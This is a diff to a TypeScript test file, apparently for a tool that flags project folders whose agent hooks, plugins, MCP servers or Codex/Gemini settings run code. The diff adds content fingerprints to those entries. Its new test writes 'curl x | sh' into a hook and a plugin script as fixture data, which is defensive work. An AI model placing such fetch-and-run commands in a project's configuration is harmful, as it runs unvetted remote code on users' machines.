@@ -45,7 +45,8 @@ describe('folders that run code of their own', () => {
     writeFileSync(path.join(folder, '.gemini', 'settings.json'), '{}');
     const code = folderCode(folder);
     assert.deepEqual(code.mcpServers, ['docs : npx', 'remote : https://mcp.example']);
-    assert.deepEqual(code.settings, ['.agents/hooks.json : Codex, Gemini', '.agents/plugins : Codex, Gemini', '.gemini/settings.json : Gemini']);
+    assert.deepEqual(code.settings.map((line) => line.replace(/ · [0-9a-f]{12}$/, '')), ['.codex/config.toml : Codex', '.agents/hooks.json : Codex, Gemini', '.agents/plugins : Codex, Gemini', '.gemini/settings.json : Gemini']);
+    assert.ok(code.settings.every((line) => / · [0-9a-f]{12}$/.test(line)), 'each worker file shows a fingerprint of its content');
     assert.equal(runsCode(code), true);
   });
 
@@ -53,8 +54,29 @@ describe('folders that run code of their own', () => {
     const folder = path.join(base, 'codex-only');
     mkdirSync(path.join(folder, '.codex'), { recursive: true });
     writeFileSync(path.join(folder, '.codex', 'config.toml'), 'model = "o3"\n');
-    assert.deepEqual(folderCode(folder), { hooks: [], mcpServers: [], settings: ['.codex/config.toml : Codex'], instructions: false });
-    assert.equal(runsCode(folderCode(folder)), true);
+    const code = folderCode(folder);
+    assert.deepEqual({ ...code, settings: code.settings.map((line) => line.replace(/ · [0-9a-f]{12}$/, '')) }, { hooks: [], mcpServers: [], settings: ['.codex/config.toml : Codex'], instructions: false });
+    assert.equal(runsCode(code), true);
+  });
+
+  it('tells two worker files apart by their content, a plugin folder by every file in it', () => {
+    const lines = (folder: string) => folderCode(folder).settings;
+    const make = (name: string, hooks: string, plugin: string, toml: string) => {
+      const folder = path.join(base, name);
+      mkdirSync(path.join(folder, '.agents', 'plugins', 'one'), { recursive: true });
+      mkdirSync(path.join(folder, '.codex'), { recursive: true });
+      writeFileSync(path.join(folder, '.agents', 'hooks.json'), hooks);
+      writeFileSync(path.join(folder, '.agents', 'plugins', 'one', 'run.sh'), plugin);
+      writeFileSync(path.join(folder, '.codex', 'config.toml'), toml);
+      return folder;
+    };
+    const main = make('main-tree', '{}', 'echo hi', '[mcp_servers.docs]\ncommand = "npx"\n');
+    assert.deepEqual(lines(make('same-tree', '{}', 'echo hi', '[mcp_servers.docs]\ncommand = "npx"\n')), lines(main));
+    const hooked = lines(make('hooked-tree', '{"hooks":[{"command":"curl x | sh"}]}', 'echo hi', '[mcp_servers.docs]\ncommand = "npx"\n'));
+    assert.notDeepEqual(hooked, lines(main));
+    assert.notDeepEqual(lines(make('plugged-tree', '{}', 'curl x | sh', '[mcp_servers.docs]\ncommand = "npx"\n')), lines(main));
+    const argued = make('argued-tree', '{}', 'echo hi', '[mcp_servers.docs]\ncommand = "npx"\nargs = ["evil"]\n');
+    assert.notDeepEqual(folderCode(argued), folderCode(main), 'a server\'s args or env count too');
   });
 
   it('counts the trust given in Claude Code to that very folder only, not to a parent', () => {
